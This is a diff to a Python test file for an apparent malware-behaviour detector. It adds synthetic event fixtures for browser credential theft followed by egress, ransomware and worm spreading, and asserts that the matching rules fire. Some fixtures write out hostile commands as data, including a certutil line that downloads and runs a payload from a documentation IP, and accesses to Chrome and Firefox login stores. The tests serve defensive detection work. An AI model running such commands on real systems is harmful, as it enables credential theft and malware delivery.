@@ -5,6 +5,7 @@ from datetime import datetime, timedelta, timezone
 from pathlib import Path
 from threading import Barrier
 
+import pytest
 from fastapi.testclient import TestClient
 
 from localrun.db import SessionLocal
@@ -289,6 +290,7 @@ def test_idle_os_background_traffic_produces_zero_findings():
         result = analyze(db, analysis_id)
     assert not result.findings
     assert result.verdict.score == 0
+    assert not result.category_signals
     suppressed_rules = {item.rule_id for item in result.suppressed_findings}
     assert "NEW_EXEC_HASH" in suppressed_rules
     hash_item = next(item for item in result.suppressed_findings if item.rule_id == "NEW_EXEC_HASH")
@@ -435,3 +437,268 @@ def test_yara_engine_is_optional_handles_broken_rules_and_caches(monkeypatch, tm
     assert first and first[0]["rule"] == "Synthetic_Combination"
     assert engine.scan_file(sample) == first
     assert scans["count"] == count
+
+
+def test_shipped_yara_rules_all_compile():
+    yara = pytest.importorskip("yara")
+    rules_dir = Path(yara_module.__file__).with_name("rules")
+    files = sorted([*rules_dir.glob("*.yar"), *rules_dir.glob("*.yara")])
+    assert files, "expected at least one shipped YARA rule file"
+    for path in files:
+        yara.compile(filepath=str(path))
+
+
+def test_multi_browser_credential_theft_then_egress_fires_and_correlates():
+    rows = [
+        event(0, "process", "create", pid=900, ppid=50, name="stealer.exe", path=r"C:\Users\analyst\AppData\Local\Temp\stealer.exe"),
+        event(1, "file", "open_sensitive", pid=900, name="stealer.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Login Data"),
+        event(1.5, "file", "open_sensitive", pid=900, name="stealer.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Cookies"),
+        event(2, "file", "open_sensitive", pid=900, name="stealer.exe", target=r"C:\Users\analyst\AppData\Roaming\Mozilla\Firefox\Profiles\abc.default\key4.db"),
+        event(3, "network", "connect", pid=900, name="stealer.exe", dst_ip="203.0.113.77", dst_port=4444, protocol="tcp"),
+    ]
+    analysis_id = create_analysis("multi-browser-stealer-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert {"CRED_BROWSER_STORE_ACCESS", "CRED_DPAPI_MASTERKEY_ACCESS", "CRED_MULTI_BROWSER_ENUM", "CRED_STORE_ACCESS_THEN_EGRESS"} <= rules
+    multi = next(item for item in result.findings if item.rule_id == "CRED_MULTI_BROWSER_ENUM")
+    assert multi.severity == "high"
+    assert set(multi.evidence["families"]) == {"chromium", "firefox"}
+    assert any(item.rule_id == "CRED_STORE_ACCESS_THEN_EGRESS" and item.category == "network" for item in result.findings)
+
+
+def test_browser_reading_its_own_store_is_never_a_credential_finding():
+    rows = [
+        event(0, "process", "create", pid=950, ppid=50, name="chrome.exe", path=r"C:\Program Files\Google\Chrome\Application\chrome.exe"),
+        event(1, "file", "open_sensitive", pid=950, name="chrome.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Cookies"),
+        event(2, "file", "open_sensitive", pid=950, name="chrome.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Login Data"),
+        event(3, "file", "open_sensitive", pid=950, name="chrome.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Cookies"),
+    ]
+    analysis_id = create_analysis("browser-own-store-access-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings} | {item.rule_id for item in result.suppressed_findings}
+    assert not any(rule_id.startswith("CRED_") for rule_id in rules)
+
+
+def test_allowlisted_indexer_touching_credential_store_is_not_flagged():
+    rows = [
+        event(0, "process", "create", pid=960, ppid=4, name="searchindexer.exe", path=r"C:\Windows\System32\SearchIndexer.exe"),
+        event(1, "file", "open_sensitive", pid=960, name="searchindexer.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Cookies"),
+    ]
+    analysis_id = create_analysis("indexer-credential-allowlist-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings} | {item.rule_id for item in result.suppressed_findings}
+    assert not any(rule_id.startswith("CRED_") for rule_id in rules)
+
+
+def test_download_tool_drop_execute_correlation():
+    rows = [
+        event(0, "process", "create", pid=970, ppid=50, name="certutil.exe", path=r"C:\Windows\System32\certutil.exe", target=r"certutil.exe -urlcache -f http://198.51.100.4/payload.exe C:\Users\analyst\AppData\Local\Temp\payload.exe"),
+        event(1, "file", "create", pid=970, name="certutil.exe", target=r"C:\Users\analyst\AppData\Local\Temp\payload.exe"),
+        event(5, "process", "create", pid=971, ppid=50, name="payload.exe", path=r"C:\Users\analyst\AppData\Local\Temp\payload.exe"),
+    ]
+    analysis_id = create_analysis("download-drop-execute-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert "DOWNLOAD_DROP_EXECUTE" in rules
+
+
+def test_rat_recurring_network_command_pattern_and_shell_child():
+    rows = [
+        event(0, "process", "create", pid=990, ppid=50, name="agent.exe", path=r"C:\Users\analyst\AppData\Local\Temp\agent.exe"),
+        event(1, "network", "connect", pid=990, name="agent.exe", dst_ip="203.0.113.99", dst_port=4444, protocol="tcp"),
+        event(2, "network", "receive", pid=990, name="agent.exe", dst_ip="203.0.113.99", dst_port=4444, protocol="tcp"),
+        event(3, "process", "create", pid=991, ppid=990, name="cmd.exe", path=r"C:\Windows\System32\cmd.exe", target="cmd.exe /c whoami"),
+        event(10, "network", "receive", pid=990, name="agent.exe", dst_ip="203.0.113.99", dst_port=4444, protocol="tcp"),
+        event(11, "process", "create", pid=992, ppid=990, name="cmd.exe", path=r"C:\Windows\System32\cmd.exe", target="cmd.exe /c ipconfig"),
+    ]
+    analysis_id = create_analysis("rat-c2-pattern-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert {"NETWORK_PROCESS_SHELL_CHILD", "RECURRING_NETWORK_COMMAND_PATTERN"} <= rules
+
+
+def test_signed_updater_regular_polling_beacon_is_not_a_visible_finding():
+    rows = [
+        event(0, "process", "create", pid=980, ppid=4, name="updater.exe", path=r"C:\Windows\System32\updater.exe", target="updater.exe"),
+        event(0.1, "process", "metadata", pid=980, name="updater.exe", path=r"C:\Windows\System32\updater.exe", detail=signed_metadata()),
+        event(1, "network", "connect", pid=980, name="updater.exe", dst_ip="203.0.113.90", dst_port=443, protocol="tcp"),
+        event(5, "network", "connect", pid=980, name="updater.exe", dst_ip="203.0.113.90", dst_port=443, protocol="tcp"),
+        event(9, "network", "connect", pid=980, name="updater.exe", dst_ip="203.0.113.90", dst_port=443, protocol="tcp"),
+        event(13, "network", "connect", pid=980, name="updater.exe", dst_ip="203.0.113.90", dst_port=443, protocol="tcp"),
+        event(17, "network", "connect", pid=980, name="updater.exe", dst_ip="203.0.113.90", dst_port=443, protocol="tcp"),
+    ]
+    analysis_id = create_analysis("signed-updater-beacon-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    assert not any(item.rule_id == "REGULAR_BEACON_INTERVAL" for item in result.findings)
+    assert any(item.rule_id == "REGULAR_BEACON_INTERVAL" for item in result.suppressed_findings)
+
+
+def test_sysmon_injection_events_fire_remote_thread_and_process_access_rules():
+    rows = [
+        event(0, "process", "create", pid=4200, ppid=50, name="loader.exe", path=r"C:\Users\analyst\AppData\Local\Temp\loader.exe"),
+        event(1, "injection", "remote_thread", pid=4200, name="loader.exe", target="explorer.exe", detail='{"target_pid": 1500, "target_image": "explorer.exe"}'),
+        event(2, "injection", "process_access", pid=4200, name="loader.exe", target="lsass.exe", detail='{"target_pid": 612, "target_image": "lsass.exe", "granted_access": "0x1410"}'),
+    ]
+    analysis_id = create_analysis("sysmon-injection-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert {"SYSMON_REMOTE_THREAD", "SYSMON_PROCESS_ACCESS_SENSITIVE"} <= rules
+
+
+def test_av_edr_process_access_is_not_flagged_as_injection():
+    rows = [
+        event(0, "process", "create", pid=500, ppid=4, name="msmpeng.exe", path=r"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18\MsMpEng.exe"),
+        event(1, "injection", "process_access", pid=500, name="msmpeng.exe", target="lsass.exe", detail='{"target_pid": 612, "target_image": "lsass.exe", "granted_access": "0x1410"}'),
+    ]
+    analysis_id = create_analysis("av-edr-injection-allowlist-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings} | {item.rule_id for item in result.suppressed_findings}
+    assert "SYSMON_PROCESS_ACCESS_SENSITIVE" not in rules
+
+
+def test_worm_self_replication_removable_drive_and_autorun_fixture():
+    digest = "e" * 64
+    rows = [
+        event(0, "process", "create", pid=1100, ppid=50, name="worm.exe", path=r"C:\Users\analyst\AppData\Local\Temp\worm.exe", sha256=digest),
+        event(1, "file", "create", pid=1100, name="worm.exe", target=r"E:\worm.exe", sha256=digest),
+        event(2, "file", "create", pid=1100, name="worm.exe", target=r"E:\autorun.inf"),
+    ]
+    analysis_id = create_analysis("worm-self-replication-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert {"SELF_REPLICATION", "REMOVABLE_DRIVE_WRITE", "AUTORUN_INF_DROP"} <= rules
+    worm_signal = next(item for item in result.category_signals if item.category == "worm")
+    assert worm_signal.confidence > 0
+    assert "SELF_REPLICATION" in worm_signal.contributing_rules
+
+
+def test_existing_executable_modified_fixture():
+    rows = [
+        event(0, "process", "create", pid=1200, ppid=50, name="infector.exe", path=r"C:\Users\analyst\AppData\Local\Temp\infector.exe"),
+        event(1, "file", "write", pid=1200, name="infector.exe", target=r"C:\Program Files\Notepad++\notepad++.exe"),
+    ]
+    analysis_id = create_analysis("existing-exe-modified-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert "EXISTING_EXECUTABLE_MODIFIED" in rules
+
+
+def test_installer_writing_its_own_dropped_executable_is_not_flagged_as_modification():
+    rows = [
+        event(0, "process", "create", pid=1300, ppid=50, name="installer.exe", path=r"C:\Users\analyst\Downloads\installer.exe"),
+        event(1, "file", "create", pid=1300, name="installer.exe", target=r"C:\Program Files\MyApp\myapp.exe"),
+        event(2, "file", "write", pid=1300, name="installer.exe", target=r"C:\Program Files\MyApp\myapp.exe"),
+    ]
+    analysis_id = create_analysis("installer-own-drop-write-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert "EXISTING_EXECUTABLE_MODIFIED" not in rules
+
+
+def test_network_share_spread_fixture():
+    rows = [
+        event(0, "process", "create", pid=1400, ppid=50, name="spreader.exe", path=r"C:\Users\analyst\AppData\Local\Temp\spreader.exe"),
+        event(1, "file", "create", pid=1400, name="spreader.exe", target=r"\\FILESERVER\Share\spreader.exe"),
+    ]
+    analysis_id = create_analysis("network-share-spread-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert "NETWORK_SHARE_SPREAD" in rules
+
+
+def test_normal_install_to_program_files_is_not_flagged_as_removable_drive_write():
+    rows = [
+        event(0, "process", "create", pid=1500, ppid=50, name="installer.exe", path=r"C:\Users\analyst\Downloads\installer.exe"),
+        event(1, "file", "create", pid=1500, name="installer.exe", target=r"C:\Program Files\MyApp\myapp.exe"),
+    ]
+    analysis_id = create_analysis("normal-install-drive-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert "REMOVABLE_DRIVE_WRITE" not in rules
+    assert "NETWORK_SHARE_SPREAD" not in rules
+
+
+def test_ransomware_mass_modification_extension_funneling_and_note():
+    pid = 1600
+    rows = [event(0, "process", "create", pid=pid, ppid=50, name="crypt.exe", path=r"C:\Users\analyst\AppData\Local\Temp\crypt.exe")]
+    directories = [r"C:\Users\analyst\Documents", r"C:\Users\analyst\Pictures", r"C:\Users\analyst\Desktop"]
+    for i in range(24):
+        directory = directories[i % 3]
+        rows.append(event(1 + i * 0.5, "file", "rename", pid=pid, name="crypt.exe", target=f"{directory}\\file{i}.docx.locked"))
+    rows.append(event(15, "file", "create", pid=pid, name="crypt.exe", target=r"C:\Users\analyst\Documents\READ_ME.txt"))
+    analysis_id = create_analysis("ransomware-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert {"MASS_FILE_MODIFICATION", "EXTENSION_FUNNELING", "RANSOM_NOTE_DROPPED"} <= rules
+    ransomware_signal = next(item for item in result.category_signals if item.category == "ransomware")
+    assert ransomware_signal.confidence > 0
+
+
+def test_zip_extraction_burst_does_not_elevate_verdict_without_corroboration():
+    pid = 1700
+    rows = [event(0, "process", "create", pid=pid, ppid=50, name="unzip.exe", path=r"C:\Program Files\7-Zip\7zG.exe")]
+    directories = [r"C:\Users\analyst\Documents\extracted", r"C:\Users\analyst\Documents\extracted\src", r"C:\Users\analyst\Documents\extracted\assets"]
+    extensions = [".txt", ".png", ".json", ".md", ".csv"]
+    for i in range(24):
+        directory = directories[i % 3]
+        extension = extensions[i % len(extensions)]
+        rows.append(event(1 + i * 0.3, "file", "create", pid=pid, name="unzip.exe", target=f"{directory}\\file{i}{extension}"))
+        rows.append(event(1.1 + i * 0.3, "file", "write", pid=pid, name="unzip.exe", target=f"{directory}\\file{i}{extension}"))
+    analysis_id = create_analysis("zip-extraction-burst-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert "EXTENSION_FUNNELING" not in rules
+    assert "RANSOM_NOTE_DROPPED" not in rules
+    assert result.verdict.level not in {"High risk", "Malicious-like behavior"}
+
+
+def test_high_entropy_rewrite_detected_from_real_sampled_files(tmp_path):
+    pid = 1800
+    directories = [tmp_path / "docs", tmp_path / "pics", tmp_path / "desktop"]
+    for directory in directories:
+        directory.mkdir()
+    rows = [event(0, "process", "create", pid=pid, ppid=50, name="crypt.exe", path=r"C:\Users\analyst\AppData\Local\Temp\crypt.exe")]
+    high_entropy_sample = bytes(range(256)) * 16
+    for i in range(24):
+        directory = directories[i % 3]
+        file_path = directory / f"file{i}.locked"
+        file_path.write_bytes(high_entropy_sample)
+        rows.append(event(1 + i * 0.5, "file", "write", pid=pid, name="crypt.exe", target=str(file_path)))
+    analysis_id = create_analysis("high-entropy-rewrite-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    rules = {item.rule_id for item in result.findings}
+    assert {"MASS_FILE_MODIFICATION", "HIGH_ENTROPY_REWRITE"} <= rules
+
+
+def test_compound_sample_produces_multiple_independent_category_signals():
+    rows = [
+        event(0, "process", "create", pid=1900, ppid=50, name="worm.exe", path=r"C:\Users\analyst\AppData\Local\Temp\worm.exe"),
+        event(1, "file", "create", pid=1900, name="worm.exe", target=r"E:\worm.exe"),
+        event(2, "file", "create", pid=1900, name="worm.exe", target=r"E:\autorun.inf"),
+        event(0, "process", "create", pid=1901, ppid=50, name="stealer.exe", path=r"C:\Users\analyst\AppData\Local\Temp\stealer.exe"),
+        event(1, "file", "open_sensitive", pid=1901, name="stealer.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Login Data"),
+        event(1.5, "file", "open_sensitive", pid=1901, name="stealer.exe", target=r"C:\Users\analyst\AppData\Local\Google\Chrome\User Data\Default\Cookies"),
+        event(2, "file", "open_sensitive", pid=1901, name="stealer.exe", target=r"C:\Users\analyst\AppData\Roaming\Mozilla\Firefox\Profiles\abc.default\key4.db"),
+    ]
+    analysis_id = create_analysis("compound-multi-category-fixture", rows)
+    with SessionLocal() as db:
+        result = analyze(db, analysis_id)
+    categories = {item.category for item in result.category_signals}
+    assert {"worm", "stealer"} <= categories
+    assert len(result.category_signals) >= 2
